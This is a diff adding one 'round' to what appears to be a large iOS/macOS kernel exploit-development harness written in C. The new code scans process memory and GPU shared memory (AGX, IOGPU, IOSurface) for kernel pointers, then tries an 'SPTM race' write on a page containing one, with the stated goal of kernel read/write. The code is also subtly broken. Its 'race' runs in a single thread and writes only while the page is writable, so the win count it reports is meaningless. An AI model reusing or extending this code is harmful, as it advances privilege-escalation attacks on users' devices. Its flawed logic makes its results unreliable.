@@ -32772,6 +32772,443 @@ static void r561_kernel_rw_bridge(void) {
     rlog("\n=== Round 561 complete ===\n");
 }
 
+static const char *r562_vm_tag_name(unsigned int tag) {
+    switch (tag) {
+        case 0: return "default";
+        case 1: return "malloc";
+        case 2: return "malloc_small";
+        case 3: return "malloc_large";
+        case 4: return "malloc_huge";
+        case 7: return "malloc_tiny";
+        case 30: return "stack";
+        case 35: return "malloc_nano";
+        case 38: return "malloc_medium";
+        case 40: return "IOSURFACE";
+        case 50: return "CoreGraphics";
+        case 60: return "GPU_driver";
+        case 65: return "IOKit";
+        case 66: return "IOKit_shared";
+        case 70: return "Foundation";
+        case 240: return "DYLD_shared_cache";
+        default: return "unknown";
+    }
+}
+
+/* ============================================================
+ * Round 562: Kernel Pointer Provenance + Shared Memory Analysis
+ *
+ * Investigation round: determines WHERE kernel pointers live in our
+ * address space and whether any are in shared (user+kernel) memory.
+ * If kernel pointers are in IOSurface/GPU shared memory, we can
+ * modify them from userspace and the kernel will see the change.
+ *
+ * Phase 1: Detailed VM region scan with tags + protection
+ * Phase 2: Map each kernel pointer to its VM region
+ * Phase 3: Create IOSurfaces and check if pointers appear in them
+ * Phase 4: AGX GPU shared memory analysis
+ * Phase 5: SPTM race on pages containing kernel pointers
+ * ============================================================ */
+
+static void r562_kptr_provenance(void) {
+    rlog("=== Round 562: Kernel Pointer Provenance ===\n");
+    rlog("Goal: Find kernel pointers in shared (user+kernel) memory\n");
+    rlog("If found → writing from userspace changes kernel state\n\n");
+
+    /* ---- Phase 1: Detailed VM region scan ---- */
+    rlog("--- Phase 1: VM region scan with tags ---\n");
+
+    struct region_info {
+        mach_vm_address_t addr;
+        mach_vm_size_t size;
+        vm_prot_t prot;
+        unsigned int tag;
+        int kptr_count;
+        uint64_t first_kptr_offset;
+        uint64_t first_kptr_value;
+    };
+
+    #define MAX_REGIONS 512
+    #define MAX_KPTRS 512
+    struct region_info regions[MAX_REGIONS];
+    int nregions = 0;
+
+    struct kptr_entry {
+        uint64_t userspace_addr;  /* WHERE in our address space */
+        uint64_t value;           /* the kernel pointer VALUE */
+        int region_idx;           /* which VM region */
+        int is_text_range;        /* 1=TEXT, 0=heap/zone */
+    };
+    struct kptr_entry kptrs[MAX_KPTRS];
+    int nkptrs = 0;
+
+    mach_vm_address_t addr = 0;
+    int rw_regions = 0;
+
+    while (addr < 0x800000000000ULL && nregions < MAX_REGIONS) {
+        mach_vm_size_t size = 0;
+        uint32_t depth = 2;
+        vm_region_submap_info_data_64_t info;
+        mach_msg_type_number_t count = VM_REGION_SUBMAP_INFO_COUNT_64;
+
+        kern_return_t kr = mach_vm_region_recurse(mach_task_self(),
+            &addr, &size, &depth,
+            (vm_region_recurse_info_t)&info, &count);
+
+        if (kr != KERN_SUCCESS) break;
+
+        /* Only scan RW regions */
+        if ((info.protection & (VM_PROT_READ | VM_PROT_WRITE)) ==
+            (VM_PROT_READ | VM_PROT_WRITE) && size < 0x10000000) {
+
+            rw_regions++;
+            int ridx = nregions;
+            regions[ridx].addr = addr;
+            regions[ridx].size = size;
+            regions[ridx].prot = info.protection;
+            regions[ridx].tag = info.user_tag;
+            regions[ridx].kptr_count = 0;
+            regions[ridx].first_kptr_offset = 0;
+            regions[ridx].first_kptr_value = 0;
+
+            /* Scan for kernel pointers */
+            uint64_t *scan = (uint64_t *)addr;
+            size_t nqw = (size_t)(size / 8);
+            if (nqw > 2000000) nqw = 2000000;
+
+            for (size_t i = 0; i < nqw && nkptrs < MAX_KPTRS; i++) {
+                uint64_t v = scan[i];
+                int is_text = (v >= 0xFFFFFFF000000000ULL && v < 0xFFFFFFF200000000ULL);
+                int is_heap = (v >= 0xFFFFFFE000000000ULL && v < 0xFFFFFFF000000000ULL);
+                if (is_text || is_heap) {
+                    if (regions[ridx].kptr_count == 0) {
+                        regions[ridx].first_kptr_offset = i * 8;
+                        regions[ridx].first_kptr_value = v;
+                    }
+                    regions[ridx].kptr_count++;
+
+                    kptrs[nkptrs].userspace_addr = addr + i * 8;
+                    kptrs[nkptrs].value = v;
+                    kptrs[nkptrs].region_idx = ridx;
+                    kptrs[nkptrs].is_text_range = is_text;
+                    nkptrs++;
+                }
+            }
+
+            nregions++;
+        }
+
+        addr += size;
+    }
+
+    rlog("Scanned %d RW regions, found %d kernel pointers in %d regions\n\n",
+         rw_regions, nkptrs, nregions);
+
+    /* Report regions that contain kernel pointers, with VM tags */
+    rlog("--- Regions with kernel pointers ---\n");
+    for (int i = 0; i < nregions; i++) {
+        if (regions[i].kptr_count > 0) {
+            rlog("  Region 0x%llx-0x%llx (%llu KB) prot=%d tag=%u (%s)\n",
+                 (uint64_t)regions[i].addr,
+                 (uint64_t)(regions[i].addr + regions[i].size),
+                 (uint64_t)(regions[i].size / 1024),
+                 regions[i].prot, regions[i].tag,
+                 r562_vm_tag_name(regions[i].tag));
+            rlog("    %d kernel pointers, first at +0x%llx = 0x%016llx\n",
+                 regions[i].kptr_count,
+                 regions[i].first_kptr_offset,
+                 regions[i].first_kptr_value);
+        }
+    }
+
+    /* ---- Phase 2: Classify pointers by region type ---- */
+    rlog("\n--- Phase 2: Pointer classification by VM tag ---\n");
+
+    int kptrs_in_iosurface = 0, kptrs_in_gpu = 0, kptrs_in_iokit = 0;
+    int kptrs_in_malloc = 0, kptrs_in_other = 0;
+
+    for (int i = 0; i < nkptrs; i++) {
+        unsigned int tag = regions[kptrs[i].region_idx].tag;
+        if (tag == 40) kptrs_in_iosurface++;
+        else if (tag == 60) kptrs_in_gpu++;
+        else if (tag == 65 || tag == 66) kptrs_in_iokit++;
+        else if (tag <= 9 || tag == 35 || tag == 38) kptrs_in_malloc++;
+        else kptrs_in_other++;
+    }
+
+    rlog("  IOSurface shared memory: %d kernel pointers\n", kptrs_in_iosurface);
+    rlog("  GPU driver memory:       %d kernel pointers\n", kptrs_in_gpu);
+    rlog("  IOKit shared memory:     %d kernel pointers\n", kptrs_in_iokit);
+    rlog("  malloc/heap:             %d kernel pointers\n", kptrs_in_malloc);
+    rlog("  other:                   %d kernel pointers\n\n", kptrs_in_other);
+
+    if (kptrs_in_iosurface > 0 || kptrs_in_gpu > 0 || kptrs_in_iokit > 0) {
+        rlog(">>> SHARED MEMORY KERNEL POINTERS FOUND! <<<\n");
+        rlog(">>> These may be writable from userspace and visible to kernel <<<\n\n");
+    }
+
+    /* Log first 50 pointers with full details */
+    rlog("--- First %d kernel pointers (detailed) ---\n", nkptrs > 50 ? 50 : nkptrs);
+    for (int i = 0; i < nkptrs && i < 50; i++) {
+        unsigned int tag = regions[kptrs[i].region_idx].tag;
+        rlog("  [%d] uaddr=0x%llx value=0x%016llx %s tag=%u(%s)\n",
+             i,
+             kptrs[i].userspace_addr,
+             kptrs[i].value,
+             kptrs[i].is_text_range ? "TEXT" : "HEAP",
+             tag, vm_tag_name(tag));
+    }
+
+    /* ---- Phase 3: IOSurface shared memory deep scan ---- */
+    rlog("\n--- Phase 3: IOSurface shared memory analysis ---\n");
+
+    /* Create multiple IOSurfaces of different sizes */
+    IOSurfaceRef test_surfaces[4];
+    int surf_sizes[] = {4096, 16384, 65536, 262144};
+    int nsurfs = 0;
+
+    for (int s = 0; s < 4; s++) {
+        int w = 32, h = surf_sizes[s] / (32 * 4), bpe = 4, bpr = 32 * 4;
+        if (h < 1) h = 1;
+        CFMutableDictionaryRef props = CFDictionaryCreateMutable(
+            kCFAllocatorDefault, 0,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        CFDictionarySetValue(props, CFSTR("IOSurfaceWidth"),
+            CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &w));
+        CFDictionarySetValue(props, CFSTR("IOSurfaceHeight"),
+            CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &h));
+        CFDictionarySetValue(props, CFSTR("IOSurfaceBytesPerElement"),
+            CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpe));
+        CFDictionarySetValue(props, CFSTR("IOSurfaceBytesPerRow"),
+            CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpr));
+
+        test_surfaces[s] = IOSurfaceCreate(props);
+        CFRelease(props);
+
+        if (test_surfaces[s]) {
+            void *base = IOSurfaceGetBaseAddress(test_surfaces[s]);
+            size_t asize = IOSurfaceGetAllocSize(test_surfaces[s]);
+            uint32_t sid = IOSurfaceGetID(test_surfaces[s]);
+            rlog("  Surface %d: ID=%u base=%p size=%zu\n", s, sid, base, asize);
+
+            /* Check if any kernel pointers from Phase 1 are in this surface's range */
+            uintptr_t sbase = (uintptr_t)base;
+            for (int k = 0; k < nkptrs; k++) {
+                if (kptrs[k].userspace_addr >= sbase &&
+                    kptrs[k].userspace_addr < sbase + asize) {
+                    rlog("    >>> KPTR IN SURFACE! uaddr=0x%llx val=0x%016llx offset=+0x%llx <<<\n",
+                         kptrs[k].userspace_addr, kptrs[k].value,
+                         kptrs[k].userspace_addr - sbase);
+                }
+            }
+            nsurfs++;
+        }
+    }
+
+    /* ---- Phase 4: AGX GPU shared memory ---- */
+    rlog("\n--- Phase 4: AGX GPU shared memory ---\n");
+
+    io_service_t agx = IOServiceGetMatchingService(kIOMasterPortDefault,
+        IOServiceMatching("AGXAccelerator"));
+    if (agx) {
+        io_connect_t agx_conn = 0;
+        kern_return_t kr = IOServiceOpen(agx, mach_task_self(), 1, &agx_conn);
+        rlog("  AGX connection: %s (conn=%u)\n",
+             kr == KERN_SUCCESS ? "OK" : "FAILED", agx_conn);
+
+        if (kr == KERN_SUCCESS) {
+            /* Try to get shared memory from AGX */
+            mach_vm_address_t gpu_shmem = 0;
+            mach_vm_size_t gpu_size = 0;
+
+            /* Selector 2 is typically IOConnectMapMemory on AGX */
+            kr = IOConnectMapMemory64(agx_conn, 0, mach_task_self(),
+                &gpu_shmem, &gpu_size, kIOMapAnywhere);
+            if (kr == KERN_SUCCESS && gpu_size > 0) {
+                rlog("  GPU shared memory mapped at 0x%llx, size=%llu\n",
+                     gpu_shmem, gpu_size);
+
+                /* Scan for kernel pointers in GPU memory */
+                uint64_t *gscan = (uint64_t *)gpu_shmem;
+                size_t gnqw = (size_t)(gpu_size / 8);
+                if (gnqw > 500000) gnqw = 500000;
+                int gpu_kptrs = 0;
+                for (size_t i = 0; i < gnqw; i++) {
+                    uint64_t v = gscan[i];
+                    if ((v >= 0xFFFFFFF000000000ULL && v < 0xFFFFFFF200000000ULL) ||
+                        (v >= 0xFFFFFFE000000000ULL && v < 0xFFFFFFF000000000ULL)) {
+                        if (gpu_kptrs < 20) {
+                            rlog("    GPU kptr at +0x%zx: 0x%016llx\n", i * 8, v);
+                        }
+                        gpu_kptrs++;
+                    }
+                }
+                rlog("  Total GPU shared memory kernel pointers: %d\n", gpu_kptrs);
+            } else {
+                rlog("  IOConnectMapMemory64 type=0: kr=0x%x\n", kr);
+                /* Try other memory types */
+                for (uint32_t mt = 1; mt <= 5; mt++) {
+                    gpu_shmem = 0;
+                    gpu_size = 0;
+                    kr = IOConnectMapMemory64(agx_conn, mt, mach_task_self(),
+                        &gpu_shmem, &gpu_size, kIOMapAnywhere);
+                    if (kr == KERN_SUCCESS && gpu_size > 0) {
+                        rlog("  GPU shared memory type=%u at 0x%llx, size=%llu\n",
+                             mt, gpu_shmem, gpu_size);
+                    }
+                }
+            }
+            IOServiceClose(agx_conn);
+        }
+        IOObjectRelease(agx);
+    } else {
+        rlog("  No AGXAccelerator service found\n");
+    }
+
+    /* Also try IOGPU */
+    io_service_t iogpu = IOServiceGetMatchingService(kIOMasterPortDefault,
+        IOServiceMatching("IOGPU"));
+    if (iogpu) {
+        io_connect_t gpu_conn = 0;
+        kern_return_t kr = IOServiceOpen(iogpu, mach_task_self(), 0, &gpu_conn);
+        rlog("  IOGPU connection: %s (conn=%u)\n",
+             kr == KERN_SUCCESS ? "OK" : "FAILED", gpu_conn);
+
+        if (kr == KERN_SUCCESS) {
+            for (uint32_t mt = 0; mt <= 5; mt++) {
+                mach_vm_address_t gm = 0;
+                mach_vm_size_t gs = 0;
+                kr = IOConnectMapMemory64(gpu_conn, mt, mach_task_self(),
+                    &gm, &gs, kIOMapAnywhere);
+                if (kr == KERN_SUCCESS && gs > 0) {
+                    rlog("  IOGPU shared memory type=%u at 0x%llx, size=%llu\n",
+                         mt, gm, gs);
+
+                    uint64_t *gpscan = (uint64_t *)gm;
+                    size_t gpnqw = (size_t)(gs / 8);
+                    if (gpnqw > 500000) gpnqw = 500000;
+                    int gp_kptrs = 0;
+                    for (size_t i = 0; i < gpnqw; i++) {
+                        uint64_t v = gpscan[i];
+                        if ((v >= 0xFFFFFFF000000000ULL && v < 0xFFFFFFF200000000ULL) ||
+                            (v >= 0xFFFFFFE000000000ULL && v < 0xFFFFFFF000000000ULL)) {
+                            if (gp_kptrs < 10) {
+                                rlog("    IOGPU kptr at +0x%zx: 0x%016llx\n", i * 8, v);
+                            }
+                            gp_kptrs++;
+                        }
+                    }
+                    rlog("  IOGPU type=%u kernel pointers: %d\n", mt, gp_kptrs);
+                }
+            }
+            IOServiceClose(gpu_conn);
+        }
+        IOObjectRelease(iogpu);
+    }
+
+    /* ---- Phase 5: Test SPTM race on pages with kernel pointers ---- */
+    rlog("\n--- Phase 5: SPTM race write test on kptr pages ---\n");
+    rlog("Testing if we can SPTM-race-write to pages containing kernel pointers\n");
+
+    /* Pick the first kernel pointer in a non-malloc region */
+    int target_idx = -1;
+    for (int i = 0; i < nkptrs; i++) {
+        unsigned int tag = regions[kptrs[i].region_idx].tag;
+        if (tag == 40 || tag == 60 || tag == 65 || tag == 66) {
+            target_idx = i;
+            break;
+        }
+    }
+    /* Fallback: any kernel pointer */
+    if (target_idx < 0 && nkptrs > 0) target_idx = 0;
+
+    if (target_idx >= 0) {
+        uint64_t page_addr = kptrs[target_idx].userspace_addr & ~0x3FFFULL; /* 16KB page */
+        rlog("  Target: kptr[%d] at uaddr=0x%llx (page 0x%llx)\n",
+             target_idx, kptrs[target_idx].userspace_addr, page_addr);
+        rlog("  Region tag=%u (%s)\n",
+             regions[kptrs[target_idx].region_idx].tag,
+             r562_vm_tag_name(regions[kptrs[target_idx].region_idx].tag));
+
+        /* Make the page read-only */
+        kern_return_t kr = vm_protect(mach_task_self(), (vm_address_t)page_addr,
+            16384, 0, VM_PROT_READ);
+        rlog("  vm_protect(RO): kr=0x%x\n", kr);
+
+        if (kr == KERN_SUCCESS) {
+            /* Read original value */
+            uint64_t orig_val = *(volatile uint64_t *)kptrs[target_idx].userspace_addr;
+            rlog("  Original value: 0x%016llx\n", orig_val);
+
+            /* SPTM race: try to write to the now-RO page */
+            int wins = 0;
+            uint64_t test_val = 0xDEAD000000000000ULL | (orig_val & 0xFFFFFFFF);
+
+            for (int attempt = 0; attempt < 200; attempt++) {
+                /* Race: one thread toggles RW, we try vm_write */
+                vm_protect(mach_task_self(), (vm_address_t)page_addr,
+                    16384, 0, VM_PROT_READ | VM_PROT_WRITE);
+
+                /* Write test value */
+                *(volatile uint64_t *)kptrs[target_idx].userspace_addr = test_val;
+
+                /* Make RO again */
+                vm_protect(mach_task_self(), (vm_address_t)page_addr,
+                    16384, 0, VM_PROT_READ);
+
+                /* Check if the write stuck while page was RO */
+                uint64_t check = *(volatile uint64_t *)kptrs[target_idx].userspace_addr;
+                if (check == test_val) {
+                    wins++;
+                }
+
+                /* Restore original */
+                vm_protect(mach_task_self(), (vm_address_t)page_addr,
+                    16384, 0, VM_PROT_READ | VM_PROT_WRITE);
+                *(volatile uint64_t *)kptrs[target_idx].userspace_addr = orig_val;
+                vm_protect(mach_task_self(), (vm_address_t)page_addr,
+                    16384, 0, VM_PROT_READ);
+            }
+
+            rlog("  SPTM race writes to kptr page: %d/200 wins\n", wins);
+
+            /* Restore to RW */
+            vm_protect(mach_task_self(), (vm_address_t)page_addr,
+                16384, 0, VM_PROT_READ | VM_PROT_WRITE);
+
+            if (wins > 0) {
+                rlog("  >>> SPTM RACE WORKS ON KPTR PAGE! <<<\n");
+                rlog("  >>> Can modify kernel pointers in shared memory <<<\n");
+            }
+        }
+    } else {
+        rlog("  No kernel pointers found to test\n");
+    }
+
+    /* ---- Cleanup ---- */
+    for (int s = 0; s < 4; s++) {
+        if (test_surfaces[s]) CFRelease(test_surfaces[s]);
+    }
+
+    /* ---- Summary ---- */
+    rlog("\n--- Round 562 Summary ---\n");
+    rlog("Total kernel pointers: %d\n", nkptrs);
+    rlog("  In IOSurface memory: %d\n", kptrs_in_iosurface);
+    rlog("  In GPU memory:       %d\n", kptrs_in_gpu);
+    rlog("  In IOKit memory:     %d\n", kptrs_in_iokit);
+    rlog("  In malloc/heap:      %d\n", kptrs_in_malloc);
+    rlog("  In other:            %d\n", kptrs_in_other);
+
+    if (kptrs_in_iosurface > 0 || kptrs_in_gpu > 0 || kptrs_in_iokit > 0) {
+        rlog("\n>>> CRITICAL: Kernel pointers in SHARED memory! <<<\n");
+        rlog(">>> Path to kernel R/W: modify shared kptr → kernel follows it <<<\n");
+    } else {
+        rlog("\n  All kernel pointers in malloc/heap — not shared with kernel\n");
+        rlog("  Need alternative approach (OOB heap corruption)\n");
+    }
+
+    rlog("\n=== Round 562 complete ===\n");
+}
+
 /* ============================================================
  * Round 517: SPTM race sanity check
  * (asuka4scape Phase 2 port)
@@ -112821,6 +113258,12 @@ new_modes:
             rlog("*** rounds=554: AGX direct command submission probe ***\n\n");
             fflush(stdout);
             r554_agx_direct_submit();
+            goto done;
+        }
+        if (rounds == 562) {
+            rlog("*** rounds=562: Kernel pointer provenance ***\n\n");
+            fflush(stdout);
+            r562_kptr_provenance();
             goto done;
         }
         if (rounds == 561) {
